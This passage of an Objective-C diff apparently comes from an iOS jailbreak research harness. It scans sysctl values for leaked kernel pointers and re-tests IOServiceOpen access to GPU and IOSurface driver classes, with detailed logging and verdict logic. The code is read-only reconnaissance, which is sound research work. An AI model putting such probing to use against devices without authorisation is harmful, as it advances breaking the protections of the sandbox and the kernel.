+                                b89_emit([NSString stringWithFormat:@"JB89-B: [noise] sext negative %lld in %@ at +%lu",
+                                          (long long)b89_v, b89_nm, (unsigned long)b89_w]);
+                            }
+                        } else {
+                            b89_nearHits++;
+                            if (b89_nearHits <= (long)b89_NOISE_CAP) {
+                                b89_emitRaw([NSString stringWithFormat:@"JB89-B: [NEAR] %@ +%lu = 0x%016llx top32 all-ones, low32 not a small negative",
+                                             b89_nm, (unsigned long)b89_w, (unsigned long long)b89_v]);
+                            }
+                        }
+                        continue;
+                    }
+
+                    uint64_t b89_top24 = b89_v >> 40;
+                    if (b89_top24 != 0xFFFFFEULL && b89_top24 != 0xFFFFFFULL) { continue; }
+
+                    // --- kernel-space word ---
+                    b89_kptr++;
+                    b89_oidHits++;
+                    if ((b89_w & 7) == 0) { b89_kptrAligned++; } else { b89_kptrUnaligned++; }
+
+                    NSString *b89_hitLine = [NSString stringWithFormat:@"JB89-B: *** KPTR %@ oid=%@ off=+%lu%@ val=0x%016llx len=%lu",
+                                             b89_nm, b89_oidText(b89_mibArr), (unsigned long)b89_w,
+                                             ((b89_w & 7) == 0 ? @"" : @"(unaligned@4)"),
+                                             (unsigned long long)b89_v, (unsigned long)b89_vl];
+                    if ([b89_hitRec count] < (NSUInteger)b89_MAX_HIT_REC) {
+                        [b89_hitRec addObject:b89_hitLine];
+                    }
+                    // Every hit is logged OUTSIDE the detail cap. The only limits are
+                    // app-safety ones: each log line is a main-thread SwiftUI append plus
+                    // an open/write/fsync/close, so one pathological opaque leaf full of
+                    // pointers could otherwise trip the watchdog. Per-OID cap keeps one
+                    // such leaf from monopolising the budget, and EVERY OID with a hit is
+                    // still named at least once, plus recorded in b89_hitByOid in full.
+                    if (b89_oidLogged < (long)b89_HIT_PER_OID && b89_hitLines < (long)b89_HIT_GLOBAL) {
+                        b89_oidLogged++;
+                        b89_hitLines++;
+                        b89_emitRaw(b89_hitLine);
+                    }
+                }
+
+                if (b89_oidHits > 0) {
+                    b89_hitOids++;
+                    NSNumber *b89_prevHits = b89_hitByOid[b89_nm];
+                    long b89_prevN = (b89_prevHits != nil) ? [b89_prevHits longValue] : 0;
+                    b89_hitByOid[b89_nm] = @(b89_prevN + b89_oidHits);
+                    if (b89_oidHits > b89_oidLogged) {
+                        b89_emitRaw([NSString stringWithFormat:@"JB89-B: *** KPTR %@ has %ld hits total (%ld lines shown)",
+                                     b89_nm, b89_oidHits, b89_oidLogged]);
+                    }
+                }
+
+                if ((b89_read % 200) == 0) {
+                    results[@"b89_partial_read"] = @(b89_read);
+                    results[@"b89_partial_kptr"] = @(b89_kptr);
+                    isr_checkpoint(@"JB89-followup-checkpoint.json", results);
+                }
+            }
+        }
+
+        // =============================================================================
+        // SUMMARY
+        // =============================================================================
+        // R5: a run cut short by the probe budget or by the stop flag cannot support a
+        // "nothing found" conclusion, so the verdict string itself says so. Without this
+        // marker a truncated negative is byte-identical to a complete one.
+        NSString *b89_trunc = (b89_probeCapHit || b89_stoppedEarly) ? @"_TRUNC" : @"";
+        if (b89_kptr > 0) {
+            b89_verdict = [NSString stringWithFormat:@"B_KPTR_%ld_in_%ld_oids%@", b89_kptr, b89_hitOids, b89_trunc];
+        } else if (b89_nearHits > 0) {
+            b89_verdict = [NSString stringWithFormat:@"B_NEAR_%ld_NO_KPTR_read%ld%@", b89_nearHits, b89_read, b89_trunc];
+        } else if (b89_read > 0) {
+            b89_verdict = [NSString stringWithFormat:@"B_NO_KPTR_named%ld_read%ld%@", b89_named, b89_read, b89_trunc];
+        } else if (b89_named > 0) {
+            b89_verdict = [NSString stringWithFormat:@"B_ENUM_ONLY_named%ld_allreads_denied%@", b89_named, b89_trunc];
+        } else {
+            b89_verdict = [NSString stringWithFormat:@"B_NO_ENUM_mask0x%02lx%@", b89_meta_mask, b89_trunc];
+        }
+
+        results[@"b89_probed"]        = @(b89_probed);
+        results[@"b89_candidates"]    = @(b89_cands);
+        results[@"b89_named"]         = @(b89_named);
+        results[@"b89_read"]          = @(b89_read);
+        results[@"b89_kptr"]          = @(b89_kptr);
+        results[@"b89_meta_mask"]     = @(b89_meta_mask);
+        results[@"b89_meta_ok_mask"]  = @(b89_meta_ok_mask);
+        results[@"b89_meta_name"]     = @(b89_haveName);
+        results[@"b89_meta_next"]     = @(b89_haveNext);
+        results[@"b89_meta_name2oid"] = @(b89_haveN2O);
+        results[@"b89_meta_oidfmt"]   = @(b89_haveOidfmt);
+        results[@"b89_meta_oiddescr"] = @(b89_haveDescr);
+        results[@"b89_meta_name_permitted"]     = @(b89_permName);
+        results[@"b89_meta_next_permitted"]     = @(b89_permNext);
+        results[@"b89_meta_oidfmt_permitted"]   = @(b89_permOidfmt);
+        results[@"b89_meta_oiddescr_permitted"] = @(b89_permDescr);
+        results[@"b89_meta_answered"] = @(b89_metaAnswered);
+        results[@"b89_meta_denied"]   = @(b89_metaDenied);
+        results[@"b89_depth_reached"] = @(b89_depthReached);
+        results[@"b89_probe_cap_hit"] = @(b89_probeCapHit);
+        results[@"b89_stopped_early"] = @(b89_stoppedEarly);
+        results[@"b89_truncated"]     = @((b89_probeCapHit || b89_stoppedEarly) ? 1 : 0);
+        results[@"b89_resolved_count"]= @((long)[b89_resolved count]);
+        results[@"b89_name_rc0"]      = @(b89_nameRc0);
+        results[@"b89_name_fail"]     = @(b89_nameFail);
+        results[@"b89_name_empty"]    = @(b89_nameEmpty);
+        results[@"b89_fmt_ok"]        = @(b89_fmtOk);
+        results[@"b89_fmt_enoent"]    = @(b89_fmtEnoent);
+        results[@"b89_fmt_eisdir"]    = @(b89_fmtEisdir);
+        results[@"b89_fmt_eperm"]     = @(b89_fmtEperm);
+        results[@"b89_fmt_other"]     = @(b89_fmtOther);
+        results[@"b89_prune_shadow"]  = @(b89_shadowPrunes);
+        results[@"b89_prune_eisdir"]  = @(b89_eisdirPrunes);
+        results[@"b89_prune_missrun"] = @(b89_missPrunes);
+        results[@"b89_sweep_hits"]    = @(b89_sweepHits);
+        results[@"b89_auto_phase_hits"] = @(b89_autoPhaseHits);
+        results[@"b89_err_eperm"]     = @(b89_errEPERM);
+        results[@"b89_err_eacces"]    = @(b89_errEACCES);
+        results[@"b89_err_enoent"]    = @(b89_errENOENT);
+        results[@"b89_err_einval"]    = @(b89_errEINVAL);
+        results[@"b89_err_enomem"]    = @(b89_errENOMEM);
+        results[@"b89_err_eisdir"]    = @(b89_errEISDIR);
+        results[@"b89_err_other"]     = @(b89_errOther);
+        results[@"b89_shallow"]       = @(b89_shallow);
+        results[@"b89_skip_debug"]    = @(b89_skipDebug);
+        results[@"b89_empty_reads"]   = @(b89_emptyReads);
+        results[@"b89_type_node"]     = @(b89_typeNode);
+        results[@"b89_type_int"]      = @(b89_typeInt);
+        results[@"b89_type_str"]      = @(b89_typeStr);
+        results[@"b89_type_quad"]     = @(b89_typeQuad);
+        results[@"b89_type_opaque"]   = @(b89_typeOpaque);
+        results[@"b89_type_other"]    = @(b89_typeOther);
+        results[@"b89_kindless"]      = @(b89_kindless);
+        results[@"b89_nodes"]         = @(b89_nodes);
+        results[@"b89_leaves"]        = @(b89_leaves);
+        results[@"b89_no_rd_flag"]    = @(b89_noRdFlag);
+        results[@"b89_kptr_aligned"]  = @(b89_kptrAligned);
+        results[@"b89_kptr_unaligned"]= @(b89_kptrUnaligned);
+        results[@"b89_kptr_oids"]     = @(b89_hitOids);
+        results[@"b89_all_ones"]      = @(b89_allOnes);
+        results[@"b89_sext"]          = @(b89_sext);
+        results[@"b89_near_hits"]     = @(b89_nearHits);
+        results[@"b89_hunt_read"]     = @(b89_huntRead);
+        results[@"b89_hunt_denied"]   = @(b89_huntDenied);
+        results[@"b89_hunt_unreadable"] = @(b89_huntUnreadable);
+        results[@"b89_hits"]          = b89_hitRec;
+        results[@"b89_hits_by_oid"]   = b89_hitByOid;
+        results[@"b89_hunted"]        = b89_huntRec;
+        results[@"b89_denied"]        = b89_denyRec;
+        results[@"b89_inventory"]     = b89_inventory;
+        results[@"b89_suppressed"]    = @(b89_suppressed);
+        results[@"b89_verdict"]       = b89_verdict;
+
+        b89_emitRaw(@"JB89-B: ===== VECTOR B SUMMARY =====");
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: strategy=%@ meta_mask=0x%02lx ok_mask=0x%02lx candidates=%ld syscalls=%ld named=%ld read=%ld kptr=%ld",
+                     b89_strategy, b89_meta_mask, b89_meta_ok_mask, b89_cands, b89_probed,
+                     b89_named, b89_read, b89_kptr]);
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: meta data NAME=%d NEXT=%d NAME2OID=%d OIDFMT=%d OIDDESCR=%d",
+                     b89_haveName, b89_haveNext, b89_haveN2O, b89_haveOidfmt, b89_haveDescr]);
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: meta permitted NAME=%d NEXT=%d OIDFMT=%d OIDDESCR=%d",
+                     b89_permName, b89_permNext, b89_permOidfmt, b89_permDescr]);
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: census outcomes: answered-but-no-data=%ld sandbox-denied(EPERM/EACCES)=%ld",
+                     b89_metaAnswered, b89_metaDenied]);
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: prunes shadow=%ld eisdir=%ld missrun=%ld sweep_hits=%ld auto_range(>=100) hits=%ld depth=%d cap_hit=%d",
+                     b89_shadowPrunes, b89_eisdirPrunes, b89_missPrunes, b89_sweepHits,
+                     b89_autoPhaseHits, b89_depthReached, b89_probeCapHit]);
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: read errno EPERM=%ld EACCES=%ld ENOENT=%ld EINVAL=%ld ENOMEM=%ld EISDIR=%ld other=%ld",
+                     b89_errEPERM, b89_errEACCES, b89_errENOENT, b89_errEINVAL,
+                     b89_errENOMEM, b89_errEISDIR, b89_errOther]);
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: types node=%ld int=%ld str=%ld quad=%ld opaque=%ld other=%ld kindless=%ld noRD=%ld",
+                     b89_typeNode, b89_typeInt, b89_typeStr, b89_typeQuad,
+                     b89_typeOpaque, b89_typeOther, b89_kindless, b89_noRdFlag]);
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: scan kptr=%ld (aligned=%ld unaligned@4=%ld) in %ld OIDs; noise allOnes=%ld sext=%ld near=%ld",
+                     b89_kptr, b89_kptrAligned, b89_kptrUnaligned, b89_hitOids,
+                     b89_allOnes, b89_sext, b89_nearHits]);
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: hunted names read=%ld denied=%ld unreadable=%ld (denials bypass the deny-record cap)",
+                     b89_huntRead, b89_huntDenied, b89_huntUnreadable]);
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: shallow(namelen<2, unreadable by construction)=%ld skipped_debug=%ld empty_reads=%ld detail_suppressed=%ld hunt_suppressed=%ld",
+                     b89_shallow, b89_skipDebug, b89_emptyReads, b89_suppressed, b89_huntSuppressed]);
+        if (b89_probeCapHit || b89_stoppedEarly) {
+            b89_emitRaw(@"JB89-B: *** RUN WAS TRUNCATED (probe cap or stop flag): any nothing-found conclusion is UNSUPPORTED ***");
+        }
+
+        // The per-OID hit roll-call is the positive result, so it prints in full (up to a
+        // generous ceiling) regardless of any cap above.
+        if ([b89_hitByOid count] > 0) {
+            NSArray *b89_hitNames = [[b89_hitByOid allKeys] sortedArrayUsingSelector:@selector(compare:)];
+            for (NSUInteger b89_hn = 0; b89_hn < [b89_hitNames count]; b89_hn++) {
+                if (b89_hn >= (NSUInteger)b89_MAX_NAMEDUMP) {
+                    b89_emitRaw([NSString stringWithFormat:@"JB89-B: ...and %lu more OIDs with hits, all in results[b89_hits_by_oid]",
+                                 (unsigned long)([b89_hitNames count] - (NSUInteger)b89_MAX_NAMEDUMP)]);
+                    break;
+                }
+                NSString *b89_hk = [b89_hitNames objectAtIndex:b89_hn];
+                b89_emitRaw([NSString stringWithFormat:@"JB89-B: KPTR-OID %@ hits=%@", b89_hk, b89_hitByOid[b89_hk]]);
+            }
+        } else {
+            b89_emitRaw(@"JB89-B: no OID produced a kernel-space word (expected: XNU un-slides before copyout)");
+        }
+
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: verdict=%@", b89_verdict]);
+        isr_checkpoint(@"JB89-followup-checkpoint.json", results);
+        // =================== END VECTOR B ===================
+        // ===================== VECTOR C: IOServiceOpen RE-TEST =====================
+        // An earlier probe recorded IOServiceOpen on the GPU as NotPermitted and filed it as
+        // "blocked by sandbox". JB88's sandbox_check matrix says iokit-open is ALLOWED for
+        // these classes under filter 13, so the refusal came from somewhere else. This vector
+        // separates the four candidate causes by making each step report independently:
+        //   (1) IOServiceMatching            -> could the matching dictionary even be built
+        //   (2) IOServiceGetMatchingServices -> did the lookup itself fail
+        //   (3) IOIteratorNext + names       -> does the class EXIST on this device at all
+        //   (4) IOServiceOpen type 0..5      -> the exact kern_return_t, decoded
+        // Step 3 is the distinction we have never actually made: a class with zero services
+        // cannot be "blocked by the sandbox", it simply is not there.
+        //
+        // READ-ONLY. No IOConnectCallMethod, no mapping, no property writes. Any connection
+        // that opens is closed immediately.
+        //
+        // MERGED AUDIT FIXES (both auditors, every wrong-result defect carried):
+        //  F1 EXPERIMENTAL VALIDITY. The verdict used to be "if (c89_opened > 0) OPENED" at the
+        //     top of the chain, pooled over all eight classes. IOSurfaceRoot type 0 opens for
+        //     EVERY ordinary sandboxed iOS app, so that branch was a near-certainty, and the
+        //     interpretation guide reads OPENED as overturning the earlier "blocked by sandbox"
+        //     filing -- a filing about the GPU, which IOSurfaceRoot says nothing about. The
+        //     control could not come back negative on its headline claim, and a real GPU refusal
+        //     was outranked and never reached the verdict. Verdicts are now PER CLASS, the
+        //     global chain has a sayable MIXED state, and the loud success line claims nothing
+        //     about any other class.
+        //  F2 STOP-LAUNDERING. A stop landing inside step 3 released the service it had just
+        //     fetched and broke with c89_first == 0, so the class was filed and LOUDLY logged
+        //     (outside the line cap, as a hunted result) as "ABSENT -- 0 services on this
+        //     device". A C transliteration against a fake IOKit that flips isr_stopped() after
+        //     one IOIteratorNext reported absent=1 for a class with five live services. A stop
+        //     could also cut the type loop short, leaving an OPENMAP with fewer than six codes
+        //     that read as complete, with result still written as PRESENT.
+        //  F3 VERDICT CHAIN. @"STOPPED" was reachable ONLY from the pre-entry branch, so a stop
+        //     during the run fell through to REFUSED_OTHER ("services exist, opens failed") or
+        //     NO_CLASS_PRESENT ("none of the eight names exists on this device") -- both false.
+        //     The stop is now tested FIRST. Separately, c89_matched == 0 also fires when every
+        //     class took the LOOKUP_FAIL path, which is not absence either; that case has its
+        //     own verdict instead of borrowing NO_CLASS_PRESENT's meaning.
+        //  F4 kIOReturnBadArgument (0xE00002C2, from IOKit / the driver's newUserClient, "the
+        //     type is wrong, possibly fixable") and KERN_INVALID_ARGUMENT (0x4, a Mach IPC-layer
+        //     rejection of the call itself, "our harness is broken") were summed into one
+        //     counter that then drove CALLING_CONVENTION_SUSPECT. Separate counters now.
+        //  F5 The ABSENT log line asserted "so NotPermitted was never about the sandbox" -- a
+        //     conclusion about a DIFFERENT class's earlier result, glued onto this measurement.
+        //     It now states only what was measured.
+        //  F6 The OPENMAP is a verdict about ONE service object (the first the iterator handed
+        //     back), not about the class; IOProviderClass matching uses metaCast, so IOGPU /
+        //     IOAccelerator can match several nodes. The probed object and the match count are
+        //     now named in the line and in the JSON.
+        //  F7 Every IOKit pointer was resolved only through the dlopen handle, so a NULL dlopen
+        //     zeroed the whole vector with DLSYM_FAIL even though IOKit is already resident
+        //     (UIKit links it) and RTLD_DEFAULT would resolve all of them. Resolution now falls
+        //     back and logs which source was used.
+        //
+        // Every identifier carries the c89_ prefix, loop counters included: A/B/C/D/E are pasted
+        // sequentially into ONE function body and share one scope (including the local typedefs,
+        // which C permits at block scope). The exported counters are declared OUTSIDE the
+        // working scope so vectors D and E can read them even if this vector bails early.
+        // There is no return and no goto: a return here would skip vectors D and E, so the
+        // bail-out path is an if-guard, not an early exit (house rules 3 and 4).
+        int c89_matched = 0;          // class names that matched >= 1 live service
+        int c89_opened = 0;           // (class,type) pairs where IOServiceOpen == KERN_SUCCESS
+        int c89_open_fail = 0;        // (class,type) pairs where IOServiceOpen != KERN_SUCCESS
+        int c89_services_found = 0;   // total io_service_t objects enumerated across all classes
+        int c89_classes_absent = 0;   // classes whose lookup succeeded but yielded 0 services
+        int c89_lookup_fail = 0;      // classes where IOServiceGetMatchingServices itself failed
+        int c89_notprivileged = 0;    // opens refused with kIOReturnNotPrivileged   (0xE00002C1)
+        int c89_notpermitted = 0;     // opens refused with kIOReturnNotPermitted    (0xE00002E2)
+        int c89_badargument = 0;      // opens refused with kIOReturnBadArgument     (0xE00002C2)
+        int c89_kern_invalid_arg = 0; // opens refused with KERN_INVALID_ARGUMENT    (0x00000004)
+        int c89_unsupported = 0;      // opens refused with kIOReturnUnsupported     (0xE00002C7)
+        int c89_exclusive = 0;        // opens refused with kIOReturnExclusiveAccess (0xE00002C5)
+        // F2/F3: single source of truth for "this run was cut short". Declared here, before
+        // every early-exit point in this block (house rule 3), and set at each place the run can
+        // be truncated, so no partial state is ever reported as a measurement.
+        BOOL c89_aborted = NO;
+        NSMutableArray *c89_report = [NSMutableArray array];
+        NSMutableArray *c89_opened_classes = [NSMutableArray array];
+        NSMutableArray *c89_refused_classes = [NSMutableArray array];
+        NSString *c89_verdict = @"NOT_RUN";
+
+        // Bounded emitter for the UNINTERESTING remainder only. Each log() drives a SwiftUI
+        // @State append plus a scrollTo on the main thread and each isr_append_log is an
+        // open/write/fsync/close, so routine bookkeeping is capped. The HUNTED results --
+        // every service name found, every successful open, every per-class verdict, and the
+        // per-class line carrying all six return codes -- are emitted through c89_always and are
+        // NEVER capped. JB88 lost 62 of 102 directory entries to a blanket cap; not again.
+        __block int c89_lines = 0;
+        __block int c89_suppressed = 0;
+        const int c89_line_cap = 45;
+        void (^c89_always)(NSString *) = ^(NSString *c89_l) {
+            if (c89_l == nil) { return; }
+            log(c89_l);
+            isr_append_log(@"JB89-followup.log", c89_l);
+        };
+        void (^c89_emit)(NSString *) = ^(NSString *c89_l) {
+            if (c89_l == nil) { return; }
+            if (c89_lines < c89_line_cap) {
+                c89_lines++;
+                log(c89_l);
+                isr_append_log(@"JB89-followup.log", c89_l);
+            } else {
+                c89_suppressed++;
+            }
+        };
+
+        // Decoder. Values taken from xnu osfmk/mach/kern_return.h and iokit/IOKit/IOReturn.h,
+        // NOT from the informal table circulating in our own notes, which is wrong in four
+        // places and whose errors would have mislabelled this vector's entire deliverable:
+        //   0xE00002BD is kIOReturnNoMemory,  NOT NoDevice       (NoDevice      = 0xE00002C0)
+        //   0xE00002D9 is kIOReturnNotAttached, NOT NotPrivileged (NotPrivileged = 0xE00002C1)
+        //   0x5 is KERN_FAILURE, NOT KERN_INVALID_ARGUMENT        (INVALID_ARGUMENT = 0x4)
+        //   "0x2c2 == NotPermitted" conflates two codes: 0x2c2 is BadArgument's low 14 bits,
+        //   NotPermitted's are 0x2e2.
+        // Layout: sys_iokit = err_system(0x38) = 0x38<<26 = 0xE0000000, sub_iokit_common = 0,
+        // so iokit_common_err(x) == 0xE0000000|x. err_get_sub(x) = (x>>14)&0xfff,
+        // err_get_code(x) = x&0x3fff, err_get_system(x) = (x>>26)&0x3f.
+        // No C array is captured by this block (house rule 6): the table is a switch.
+        NSString *(^c89_decode)(unsigned int) = ^NSString *(unsigned int c89_kr) {
+            switch (c89_kr) {
+                case 0x00000000u: return @"KERN_SUCCESS";
+                case 0x00000001u: return @"KERN_INVALID_ADDRESS";
+                case 0x00000002u: return @"KERN_PROTECTION_FAILURE";
+                case 0x00000003u: return @"KERN_NO_SPACE";
+                case 0x00000004u: return @"KERN_INVALID_ARGUMENT";
+                case 0x00000005u: return @"KERN_FAILURE";
+                case 0x00000006u: return @"KERN_RESOURCE_SHORTAGE";
+                case 0x00000008u: return @"KERN_NO_ACCESS";
+                case 0x0000000Fu: return @"KERN_INVALID_NAME";
+                case 0x00000010u: return @"KERN_INVALID_TASK";
+                case 0x00000011u: return @"KERN_INVALID_RIGHT";
+                case 0x00000012u: return @"KERN_INVALID_VALUE";
+                case 0x00000014u: return @"KERN_INVALID_CAPABILITY";
+                case 0x0000002Eu: return @"KERN_NOT_SUPPORTED";
+                case 0x00000031u: return @"KERN_OPERATION_TIMED_OUT";
+                case 0x00000035u: return @"KERN_DENIED";
+                case 0xE0000001u: return @"kIOReturnInvalid";
+                case 0xE00002BCu: return @"kIOReturnError";
+                case 0xE00002BDu: return @"kIOReturnNoMemory";
+                case 0xE00002BEu: return @"kIOReturnNoResources";
+                case 0xE00002BFu: return @"kIOReturnIPCError";
+                case 0xE00002C0u: return @"kIOReturnNoDevice";
+                case 0xE00002C1u: return @"kIOReturnNotPrivileged";
+                case 0xE00002C2u: return @"kIOReturnBadArgument";
+                case 0xE00002C3u: return @"kIOReturnLockedRead";
+                case 0xE00002C4u: return @"kIOReturnLockedWrite";
+                case 0xE00002C5u: return @"kIOReturnExclusiveAccess";
+                case 0xE00002C6u: return @"kIOReturnBadMessageID";
+                case 0xE00002C7u: return @"kIOReturnUnsupported";
+                case 0xE00002C8u: return @"kIOReturnVMError";
+                case 0xE00002C9u: return @"kIOReturnInternalError";
+                case 0xE00002CAu: return @"kIOReturnIOError";
+                case 0xE00002CCu: return @"kIOReturnCannotLock";
+                case 0xE00002CDu: return @"kIOReturnNotOpen";
+                case 0xE00002D5u: return @"kIOReturnBusy";
+                case 0xE00002D6u: return @"kIOReturnTimeout";
+                case 0xE00002D8u: return @"kIOReturnNotReady";
+                case 0xE00002D9u: return @"kIOReturnNotAttached";
+                case 0xE00002E2u: return @"kIOReturnNotPermitted";
+                case 0xE00002EBu: return @"kIOReturnAborted";
+                case 0xE00002F0u: return @"kIOReturnNotFound";
+                default: break;
+            }
+            if (((c89_kr >> 26) & 0x3Fu) == 0x38u) {
+                return [NSString stringWithFormat:@"iokit_err(sub=0x%x,code=0x%x)", (unsigned int)((c89_kr >> 14) & 0xFFFu), (unsigned int)(c89_kr & 0x3FFFu)];
+            }
+            return @"UNKNOWN";
+        };
+
+        c89_always(@"JB89-C: === IOServiceOpen RE-TEST on sandbox-ALLOWED classes ===");
+        c89_always(@"JB89-C: step1=Matching step2=GetMatchingServices step3=enumerate+name step4=Open t0..t5");
+        c89_always(@"JB89-C: NOTE IOSurfaceRoot t0 opens for any ordinary app; it is a baseline, not a finding");
+
+        // IOKit is not statically linked here and this file never includes IOKitLib.h, so the
+        // entry points are resolved by hand (house rule 11). None of them is variadic, so a
+        // fixed-arity typedef is correct for every one. Types follow IOKitLib.h exactly;
+        // mach port / IOKit object handles are unsigned int, never int (house rule 9).
+        //   CFMutableDictionaryRef IOServiceMatching(const char *name);            CF_RETURNS_RETAINED
+        //   kern_return_t IOServiceGetMatchingServices(mach_port_t, CFDictionaryRef, io_iterator_t *);
+        //   io_object_t   IOIteratorNext(io_iterator_t);
+        //   kern_return_t IOServiceOpen(io_service_t, task_port_t, uint32_t, io_connect_t *);
+        //   kern_return_t IOServiceClose(io_connect_t);
+        //   kern_return_t IOObjectRelease(io_object_t);
+        //   kern_return_t IORegistryEntryGetName(io_registry_entry_t, io_name_t);  io_name_t = char[128]
+        //   kern_return_t IOObjectGetClass(io_object_t, io_name_t);
+        //   char *        mach_error_string(mach_error_t);                         mach_error_t = int
+        typedef CFMutableDictionaryRef (*c89_match_fn)(const char *);
+        typedef kern_return_t (*c89_getsvcs_fn)(unsigned int, CFDictionaryRef, unsigned int *);
+        typedef unsigned int  (*c89_iternext_fn)(unsigned int);
+        typedef kern_return_t (*c89_open_fn)(unsigned int, unsigned int, uint32_t, unsigned int *);
+        typedef kern_return_t (*c89_close_fn)(unsigned int);
+        typedef kern_return_t (*c89_release_fn)(unsigned int);
+        typedef kern_return_t (*c89_name_fn)(unsigned int, char *);
+        typedef char *        (*c89_macherr_fn)(int);
+
+        // RTLD_LOCAL handle, deliberately never dlclose'd: IOKit is already resident (UIKit
+        // links it) so closing frees nothing, and other vectors hold pointers taken from
+        // RTLD_DEFAULT that must stay valid for the rest of this run.
+        // F7: resolution does not depend on the dlopen succeeding. IOKit being already resident
+        // is exactly why RTLD_DEFAULT works, so a NULL handle (a path spelling change, a cache
+        // quirk) must not zero the whole vector with DLSYM_FAIL.
+        void *c89_iokit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY | RTLD_LOCAL);
+        void *c89_h = (c89_iokit != NULL) ? c89_iokit : RTLD_DEFAULT;
+        NSString *c89_symsrc = (c89_iokit != NULL) ? @"dlopen-handle" : @"RTLD_DEFAULT-fallback";
+        c89_match_fn    c89_f_match    = (c89_match_fn)dlsym(c89_h, "IOServiceMatching");
+        c89_getsvcs_fn  c89_f_getsvcs  = (c89_getsvcs_fn)dlsym(c89_h, "IOServiceGetMatchingServices");
+        c89_iternext_fn c89_f_next     = (c89_iternext_fn)dlsym(c89_h, "IOIteratorNext");
+        c89_open_fn     c89_f_open     = (c89_open_fn)dlsym(c89_h, "IOServiceOpen");
+        c89_close_fn    c89_f_close    = (c89_close_fn)dlsym(c89_h, "IOServiceClose");
+        c89_release_fn  c89_f_release  = (c89_release_fn)dlsym(c89_h, "IOObjectRelease");
+        c89_name_fn     c89_f_regname  = (c89_name_fn)dlsym(c89_h, "IORegistryEntryGetName");
+        c89_name_fn     c89_f_objclass = (c89_name_fn)dlsym(c89_h, "IOObjectGetClass");
+        // mach_error_string returns errors[system].bad_sub for an error system with no
+        // registered table, which can be a NULL pointer, so its result is NULL-checked at every
+        // use below. It is purely decorative: every code is already decoded by c89_decode.
+        c89_macherr_fn  c89_f_macherr  = (c89_macherr_fn)dlsym(RTLD_DEFAULT, "mach_error_string");
+        // IOObjectRelease is required, not optional: without it every enumerated service would
+        // leak a mach port, and release discipline is part of this vector's contract.
+        // IOServiceClose, IORegistryEntryGetName, IOObjectGetClass and mach_error_string are
+        // each used only when non-NULL.
+        BOOL c89_ready = (c89_f_match != NULL && c89_f_getsvcs != NULL && c89_f_next != NULL &&
+                          c89_f_open != NULL && c89_f_release != NULL);
+        if (!c89_ready) {
+            c89_verdict = @"DLSYM_FAIL";
+            c89_always([NSString stringWithFormat:@"JB89-C: FATAL dlsym gate failed src=%@ iokit=%p match=%p getsvcs=%p next=%p open=%p release=%p", c89_symsrc, c89_iokit, (void *)c89_f_match, (void *)c89_f_getsvcs, (void *)c89_f_next, (void *)c89_f_open, (void *)c89_f_release]);
+        }
+        c89_always([NSString stringWithFormat:@"JB89-C: symbol source=%@ optional syms close=%p regname=%p objclass=%p macherrstr=%p", c89_symsrc, (void *)c89_f_close, (void *)c89_f_regname, (void *)c89_f_objclass, (void *)c89_f_macherr]);
+
+        if (c89_ready && !isr_stopped()) {
+            // kIOMainPortDefault is documented in IOKitLib.h as a synonym for NULL, so
+            // MACH_PORT_NULL is the portable spelling and sidesteps the
+            // kIOMasterPortDefault -> kIOMainPortDefault rename entirely.
+            const unsigned int c89_mainport = (unsigned int)0;
+            const char *c89_classes[] = {
+                "IOSurfaceRoot", "AGXAcceleratorG13X", "IOGPU", "AppleM2ScalerCSCDriver",
+                "IOAccelerator", "AGXDeviceUserClient", "IOMobileFramebuffer",
+                "IOSurfaceRootUserClient"
+            };
+            const int c89_nclasses = (int)(sizeof(c89_classes) / sizeof(c89_classes[0]));
+            // Bound on enumeration per class. Real counts are single digits; this only stops a
+            // pathological iterator from spinning the watchdog (house rule 8).
+            const int c89_max_svcs = 64;
+
+            for (int c89_ci = 0; c89_ci < c89_nclasses; c89_ci++) {
+                // F2/F3: hoisted out of the loop header so the stop is RECORDED, not just obeyed.
+                if (isr_stopped()) { c89_aborted = YES; break; }
+                NSString *c89_cls = [NSString stringWithUTF8String:c89_classes[c89_ci]];
+                if (c89_cls == nil) { c89_cls = @"<non-utf8>"; }
+                NSMutableDictionary *c89_entry = [NSMutableDictionary dictionary];
+                c89_entry[@"class"] = c89_cls;
+                NSMutableArray *c89_names = [NSMutableArray array];
+                c89_entry[@"services"] = c89_names;
+
+                // ---- step 1: build the matching dictionary.
+                CFMutableDictionaryRef c89_dict = c89_f_match(c89_classes[c89_ci]);
+                c89_entry[@"step1_matching"] = (c89_dict != NULL) ? @"OK" : @"NULL";
+                if (c89_dict == NULL) {
+                    c89_entry[@"result"] = @"MATCHING_NULL";
+                    c89_entry[@"class_verdict"] = @"MATCHING_NULL";
+                    [c89_report addObject:c89_entry];
+                    c89_always([NSString stringWithFormat:@"JB89-C: %@ step1 IOServiceMatching=NULL (cannot proceed)", c89_cls]);
+                    usleep(2000);
+                    continue;
+                }
+                c89_emit([NSString stringWithFormat:@"JB89-C: %@ step1 IOServiceMatching=%p", c89_cls, (void *)c89_dict]);
+
+                // ---- step 2: look the class up.
+                // IOServiceGetMatchingServices is annotated CF_RELEASES_ARGUMENT: it consumes
+                // one reference to c89_dict on EVERY path, success or failure. Calling CFRelease
+                // on it afterwards is an over-release, so the pointer is dropped here and never
+                // touched again.
+                unsigned int c89_iter = 0;
+                kern_return_t c89_krm = c89_f_getsvcs(c89_mainport, (CFDictionaryRef)c89_dict, &c89_iter);
+                c89_dict = NULL;
+                c89_entry[@"step2_getmatching_kr"] = [NSString stringWithFormat:@"0x%08X", (unsigned int)c89_krm];
+                c89_entry[@"step2_getmatching_name"] = c89_decode((unsigned int)c89_krm);
+                if (c89_krm != KERN_SUCCESS) {
+                    c89_lookup_fail++;
+                    c89_entry[@"result"] = @"LOOKUP_FAIL";
+                    c89_entry[@"class_verdict"] = @"LOOKUP_FAIL";
+                    [c89_report addObject:c89_entry];
